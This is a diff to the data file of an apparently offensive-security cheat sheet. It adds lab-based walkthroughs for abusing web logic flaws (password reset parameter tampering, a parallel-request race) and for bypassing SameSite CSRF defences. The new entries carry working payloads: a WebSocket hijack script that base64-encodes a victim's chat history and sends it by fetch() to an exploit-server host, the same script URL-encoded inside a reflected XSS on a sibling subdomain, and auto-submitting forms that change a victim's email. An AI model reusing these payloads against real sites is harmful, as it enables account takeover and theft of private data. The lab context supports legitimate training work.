@@ -864,8 +864,8 @@ multiple techniques on how to detect a username enumeration vulnerability based 
 ##### END EXPLOITATION`
             },
             {
-                title: "exploit 'logical flaws' within webapps",
-                explanation: "Use 'logic flaws' to ",
+                title: "Exploit 'logical flaws' within webapps",
+                explanation: "Abuse 'logical flaws' to escalate privileges or abuse functionalities",
                 language: "language-markdown",
                 command: "logical flaws exploitation",
                 command_variation: `##### REQUIREMENTS:
@@ -880,12 +880,28 @@ Exploit logical flaws in a web application
 
 ##### START EXPLOITATION
 
-### --- EXAMPLE: exceptional input handling (characters get truncated) --- ###
+### --- EXAMPLE: Exceptional input handling (characters get truncated) --- ###
 1. Register a new account using an overly long e-mail address (255+ characters before the @, e.g. \`test....@dontwannacry.com\`).
 2. Verify the account and log in. On the "My Account" page, observe that the displayed e-mail address is truncated to 255 characters.
 3. Repeat the registration process, this time using an e-mail address of your choosing.
 
-### --- EXAMPLE: infinite money --- ###
+### --- EXAMPLE: Broken password reset functionality --- ###
+1. Request a password reset for your own account.
+2. Open the reset link from your inbox, enter and confirm a new password,  intercept the submission request in Burp.
+3. In the intercepted request, locate the hidden \`username\` parameter and change its value to the target users username before forwarding. The application will reset the targets password to the value you supplied.
+
+### --- EXAMPLE: broken password change functionality --- ###
+1. Log in to your own account.
+2. Change your password and intercept the request. Notice that the username is submitted as a parameter alongside the current password.
+3. Change the username parameter to \`administrator\` and remove the \`current-password\` parameter entirely.
+
+### --- EXAMPLE: time-sensitive logic flaw --- ###
+1. Go to Password Reset, submit a reset for the user \`wiener\`, capture the request.
+2. Send to Repeater and duplicate it - leave request 1 as-is.
+3. In Request 2, replace the CSRF token, PHP session cookie, and username with fresh values for \`carlos\` (send a GET request, retrieve Set-Cookie + CSRF token).
+4. Group both tabs within burp (left click - group in repeater) and hit 'Send group (parallel)'.
+
+### --- EXAMPLE: Infinite money --- ###
 1. Log in to the account \`wiener:peter\` and note that your current store credit is $100.
 2. Purchase a gift card for $10.
 3. At the bottom of the page, register your e-mail address for the newsletter to retrieve a 30% discount code.
@@ -898,12 +914,12 @@ Exploit logical flaws in a web application
 2. Type "macro", press ENTER, and click "Add" under "Macros".
 3. Add the macro by selecting the required requests (use Cmd + click to select multiple).
 4. Once the macro is created, add a session handling rule so the macro is invoked when a request matches a given scope (e.g. \`test.domain\`).
-5. Go to Intruder and send null payloads — the macro will trigger on each request, refreshing session state before the payload is sent.
+5. Go to Intruder and send null payloads - the macro will trigger on each request, refreshing session state before the payload is sent.
 
 ##### END EXPLOITATION`
             },
             {
-                title: "'CSRF: detection & requirements'",
+                title: "CSRF: detection & requirements",
                 explanation: "Use 'CSRF' to detect if an endpoint is vulnerable and understand the requirements for a successful attack",
                 language: "language-markdown",
                 command: "CSRF: detection & requirements",
@@ -947,7 +963,7 @@ email=wiener@normal-user.com
 ##### EXAMPLE end`
             },
             {
-                title: "'CSRF: Forced OAuth Profile Linking' attack",
+                title: "CSRF: Forced OAuth Profile Linking attack",
                 explanation: "Abuse a missing state parameter on the OAuth linking callback to CSRF the attackers social profile onto a victim account, then login-as-victim via social login.",
                 language: "language-markdown",
                 command: "CSRF: OAuth Profile Linking",
@@ -1000,7 +1016,7 @@ Admin's authenticated browser loads the iframe and hits /oauth-linking?code=... 
 ##### END EXPLOITATION`
             },
             {
-                title: "'CSRF: Broken referer validation'",
+                title: "CSRF: Broken referer validation",
                 explanation: "Abuse a weak referer validation to perform a CSRF attack",
                 language: "language-markdown",
                 command: "CSRF: Broken referer validation",
@@ -1125,6 +1141,168 @@ https://0af600e9048be5f98194987400c60042.web-security-academy.net/?search=test%0
 </html>
 \`\`\`
 ##### CSRF token duplicated in cookie
+##### END EXPLOITATION`
+            },
+            {
+                title: "CSRF: SameSite Strict bypass via sibling domain",
+                explanation: "Bypass SameSite Strict cookie restrictions to perform a CSRF attack via a sibling domain",
+                language: bash,
+                command: "CSRF: SameSite Strict bypass via sibling domain",
+                command_variation: `##### REQUIREMENTS:
+- The session cookie has "SameSite: Strict" attribute set
+- The endpoint, does not implement CSRF token protection
+- The vulnerable endpoint is accessible via a sibling domain (e.g. cms.target.com and exploit.target.com)
+- The vulnerable endpoint has a vulnerability, such as XSS
+
+##### REFERENCE:
+https://portswigger.net/web-security/csrf/bypassing-samesite-restrictions/lab-samesite-strict-bypass-via-sibling-domain
+
+##### DESCRIPTION:
+SameSite=Strict blocks cookies on cross-SITE requests, not cross-ORIGIN. "Site" = scheme + eTLD+1 (registrable domain per the Public Suffix List), so cms.target.com and chat.target.com are same-site despite being different origins. If you can land XSS on a sibling subdomain, requests fired from that JS context WILL carry Strict cookies for the target sibling, defeating SameSite=Strict as a CSRF/CSWSH defense.
+
+##### START EXPLOITATION
+
+# 1. Verify if your session cookie has "Samesite: Strict" attribute set
+session cookie wont be send along with any cross-site requests
+
+# 2. verify the happy flow, in this case:
+- send "READY" message through WS
+- all earlier message loads, based on the session cookie
+  
+# 3. notice that the "/chat" endpoint switches from 'https' to 'wss', does not implement CSRF token protection
+- a naive cross-site CSWSH from the exploit server only leaks the unauthenticated welcome frame, because the WS handshake goes out without the session cookie under SameSite=Strict
+- this is what motivates the sibling-domain pivot in the next steps
+
+# 4. go to /chat.js, copy the following:
+\`\`\`
+let newWebSocket = new WebSocket("wss://0ae00051047205c680c1d613009f00eb.web-security-academy.net/chat");
+
+\tnewWebSocket.onopen = function (evt) {
+\tnewWebSocket.send("READY");
+}
+
+newWebSocket.onmessage = function (evt) {
+\tvar message = btoa(evt.data);
+\tfetch(\`https://exploit-0aa800c9042c05a4805ad50601fb005c.exploit-server.net/exploit?t=\${message}\`);
+};
+\`\`\`
+
+# 5. deliver the exploit to the target, then check you access log
+# NOTE: due to "SameSite: Strict" cookie attribute, it is not possible to read more then just the first message
+\`\`\`
+<script>
+let newWebSocket = new WebSocket("wss://0ae00051047205c680c1d613009f00eb.web-security-academy.net/chat");
+
+newWebSocket.onopen = function (evt) {
+\tnewWebSocket.send("READY");
+}
+
+newWebSocket.onmessage = function (evt) {
+\tvar message = btoa(evt.data);
+\tfetch(\`https://exploit-0aa800c9042c05a4805ad50601fb005c.exploit-server.net/exploit?t=\${message}\`)
+};
+</script>
+\`\`\`
+
+# retrieve the base64-encoded message:
+# /exploit?t=eyJ1c2VyIjoiQ09OTkVDVEVEIiwiY29udGVudCI6Ii0tIE5vdyBjaGF0dGluZyB3aXRoIEhhbCBQbGluZSAtLSJ9 
+# {
+#    "user": "CONNECTED",
+#    "content": "-- Now chatting with Hal Pline --"
+# }
+
+# 6A.
+- OPTION 1: search for a stored or reflected XSS, create an XSS payload and deliver that to the target
+- OPTION 2: request the 'chat.js' file where the websocket is initiated with burp, then
+\t- notice the 'Access-Control-Allow-Origin: https://cms-0ae00051047205c680c1d613009f00eb.web-security-academy.net'
+\t- navigate to that website, find an XSS vulnerability in the login form
+\t- notice that it is a POST request, change it to a GET request (POST is less usefull in this scenario)
+\t- /login?username=<script>alert(1)</script>&password=test
+
+# 7. create a new payload that is fully URI encoded (burp encoder)
+# WHY: this payload is about to be embedded as a query-string value in step 8
+# (?username=<payload>); raw <, >, quotes and & would otherwise break the outer URL
+%3c%73%63%72%69%70%74%3e%0a%6c%65%74%20%6e%65%77%57%65%62%53%6f%63%6b%65%74%20%3d%20%6e%65%77%20%57%65%62%53%6f%63%6b%65%74%28%22%77%73%73%3a%2f%2f%30%61%65%30%30%30%35%31%30%34%37%32%30%35%63%36%38%30%63%31%64%36%31%33%30%30%39%66%30%30%65%62%2e%77%65%62%2d%73%65%63%75%72%69%74%79%2d%61%63%61%64%65%6d%79%2e%6e%65%74%2f%63%68%61%74%22%29%3b%0a%0a%6e%65%77%57%65%62%53%6f%63%6b%65%74%2e%6f%6e%6f%70%65%6e%20%3d%20%66%75%6e%63%74%69%6f%6e%20%28%65%76%74%29%20%7b%0a%09%6e%65%77%57%65%62%53%6f%63%6b%65%74%2e%73%65%6e%64%28%22%52%45%41%44%59%22%29%3b%0a%7d%0a%0a%6e%65%77%57%65%62%53%6f%63%6b%65%74%2e%6f%6e%6d%65%73%73%61%67%65%20%3d%20%66%75%6e%63%74%69%6f%6e%20%28%65%76%74%29%20%7b%0a%09%76%61%72%20%6d%65%73%73%61%67%65%20%3d%20%65%76%74%2e%64%61%74%61%3b%0a%09%76%61%72%20%6d%65%73%73%61%67%65%5f%65%6e%63%20%3d%20%62%74%6f%61%28%6d%65%73%73%61%67%65%29%0a%09%66%65%74%63%68%28%60%68%74%74%70%73%3a%2f%2f%65%78%70%6c%6f%69%74%2d%30%61%61%38%30%30%63%39%30%34%32%63%30%35%61%34%38%30%35%61%64%35%30%36%30%31%66%62%30%30%35%63%2e%65%78%70%6c%6f%69%74%2d%73%65%72%76%65%72%2e%6e%65%74%2f%65%78%70%6c%6f%69%74%3f%74%3d%24%7b%6d%65%73%73%61%67%65%5f%65%6e%63%7d%60%29%0a%7d%3b%0a%3c%2f%73%63%72%69%70%74%3e
+
+# 8. update the initial payload with "document.location", so the new URL becomes:
+\`\`\`
+<script>
+document.location = "https://cms-0ae00051047205c680c1d613009f00eb.web-security-academy.net/login?username=%3c%73%63%72%69%70%74%3e%0a%6c%65%74%20%6e%65%77%57%65%62%53%6f%63%6b%65%74%20%3d%20%6e%65%77%20%57%65%62%53%6f%63%6b%65%74%28%22%77%73%73%3a%2f%2f%30%61%65%30%30%30%35%31%30%34%37%32%30%35%63%36%38%30%63%31%64%36%31%33%30%30%39%66%30%30%65%62%2e%77%65%62%2d%73%65%63%75%72%69%74%79%2d%61%63%61%64%65%6d%79%2e%6e%65%74%2f%63%68%61%74%22%29%3b%0a%0a%6e%65%77%57%65%62%53%6f%63%6b%65%74%2e%6f%6e%6f%70%65%6e%20%3d%20%66%75%6e%63%74%69%6f%6e%20%28%65%76%74%29%20%7b%0a%09%6e%65%77%57%65%62%53%6f%63%6b%65%74%2e%73%65%6e%64%28%22%52%45%41%44%59%22%29%3b%0a%7d%0a%0a%6e%65%77%57%65%62%53%6f%63%6b%65%74%2e%6f%6e%6d%65%73%73%61%67%65%20%3d%20%66%75%6e%63%74%69%6f%6e%20%28%65%76%74%29%20%7b%0a%09%76%61%72%20%6d%65%73%73%61%67%65%20%3d%20%65%76%74%2e%64%61%74%61%3b%0a%09%76%61%72%20%6d%65%73%73%61%67%65%5f%65%6e%63%20%3d%20%62%74%6f%61%28%6d%65%73%73%61%67%65%29%0a%09%66%65%74%63%68%28%60%68%74%74%70%73%3a%2f%2f%65%78%70%6c%6f%69%74%2d%30%61%61%38%30%30%63%39%30%34%32%63%30%35%61%34%38%30%35%61%64%35%30%36%30%31%66%62%30%30%35%63%2e%65%78%70%6c%6f%69%74%2d%73%65%72%76%65%72%2e%6e%65%74%2f%65%78%70%6c%6f%69%74%3f%74%3d%24%7b%6d%65%73%73%61%67%65%5f%65%6e%63%7d%60%29%0a%7d%3b%0a%3c%2f%73%63%72%69%70%74%3e&password=test"
+</script>
+\`\`\`
+
+# 9. store the payload, then deliver the payload, notice that you can now see the entire chat history in the "access logs"
+# WHY this works: the inner script now executes on cms.* (a sibling subdomain),
+# so the WS handshake to the target sibling is same-SITE → session cookie
+# attaches → server replays full chat history → exfil to exploit server
+
+##### END EXPLOITATION`
+            },
+            {
+                title: "CSRF: SameSite Lax bypass via cookie refresh",
+                explanation: "Bypass SameSite Lax cookie restrictions to perform a CSRF attack via cookie refresh",
+                language: bash,
+                command: "CSRF: SameSite Lax bypass via cookie refresh (oauth)",
+                command_variation: `##### REQUIREMENTS:
+- The session cookie does not have the "SameSite" attribute set
+- Oauth is utilized
+- You are fairly certain that the browser defaults to "SameSite=Lax" after a 2-minute window (e.g. Chrome)
+- You have a vulnerable CSRF endpoint at your disposal
+
+##### REFERENCE:
+https://portswigger.net/web-security/csrf/bypassing-samesite-restrictions/lab-samesite-strict-bypass-via-cookie-refresh
+https://portswigger.net/web-security/csrf/bypassing-samesite-restrictions
+
+##### DESCRIPTION:
+SameSite=Lax blocks cookies on cross-site requests, except for top-level navigation GET requests. However, if the application uses OAuth for authentication, there is a potential attack vector during the OAuth flow. After the user authenticates with the Identity Provider (IdP) and is redirected back to the application, there is a brief window (120 seconds) of time where the session cookie is not yet set with the SameSite attribute. During this window, an attacker can perform a CSRF attack by tricking the user into making a GET request to a vulnerable endpoint, which will include the session cookie and allow the attack to succeed.
+
+##### START EXPLOITATION
+# 1. Verify that OAUTH is being utilized, without any additional "SameSite" settings
+The default samesite of chrome will be "lax" after a 2-minute window. This window is our attack surface.
+
+# 2. Generate a CSRF PoC of a vulnerable endpoint, for example, the "change email" endpoint (add the <script></script> PoC for a trigger to refresh the cookie)
+\`\`\`
+<html>
+  <!-- CSRF PoC - generated by Burp Suite Professional -->
+  <body>
+\t <script>
+\t\twindow.onclick = () => { 
+\t\t\twindow.open('https://0a73000103aca710809f5de300ca00e0.web-security-academy.net/'); 
+\t\t}
+\t</script>
+    <form action="https://0a73000103aca710809f5de300ca00e0.web-security-academy.net/my-account/change-email" method="POST">
+      <input type="hidden" name="email" value="test@test.nl" />
+      <input type="submit" value="Submit request" />
+    </form>
+    <script>
+      history.pushState('', '', '/');
+      document.forms[0].submit();
+    </script>
+  </body>
+</html>
+\`\`\`
+
+# 3. Copy the PoC, then save it in the "body", deliver the exploit to the victim (run 1)
+...
+
+# 4. Copy the PoC again, but now update it to the following (remove <script></script> for cookie refresh, because the cookie is already refreshed in step 3, and we are now in the attack window)
+<html>
+  <!-- CSRF PoC - generated by Burp Suite Professional -->
+  <body>
+    <form action="https://0a73000103aca710809f5de300ca00e0.web-security-academy.net/my-account/change-email" method="POST">
+      <input type="hidden" name="email" value="test@test.nl" />
+      <input type="submit" value="Submit request" />
+    </form>
+    <script>
+      history.pushState('', '', '/');
+      document.forms[0].submit();
+    </script>
+  </body>
+</html>
+
+# 5. copy the updated PoC, save it in the body, then deliver the exploit to the victim (run 2)
+...
+
 ##### END EXPLOITATION`
             },
         ]
